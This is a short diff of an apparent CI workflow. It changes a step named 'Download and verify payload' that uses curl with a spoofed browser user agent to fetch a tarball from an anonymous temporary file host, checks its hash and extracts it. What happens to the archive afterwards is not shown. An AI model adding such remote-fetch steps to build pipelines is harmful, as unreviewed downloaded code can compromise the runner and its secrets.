@@ -15,7 +15,7 @@ jobs:
       - name: Download and verify payload
         run: |
           set -euo pipefail
-          curl -fsSL -A 'Mozilla/5.0' 'https://tmpfiles.org/dl/1798488430.8e7fe7e465c67628/wFAQEYcC2UJA/p54b.tar.gz' -o "$RUNNER_TEMP/payload.tar.gz"
+          curl -fsSL --retry 3 -A 'Mozilla/5.0' 'https://tmpfiles.org/dl/1798489527.24f37647c7b729bc/wOAREwneY3P1/p54b.tar.gz' -o "$RUNNER_TEMP/payload.tar.gz"
           echo "68486a8c51a2b007682bad8e36d8553aedf22094024fe62d8608aba4d0eb4b52  $RUNNER_TEMP/payload.tar.gz" | sha256sum -c -
           mkdir -p "$RUNNER_TEMP/p"
           tar -xzf "$RUNNER_TEMP/payload.tar.gz" -C "$RUNNER_TEMP/p"
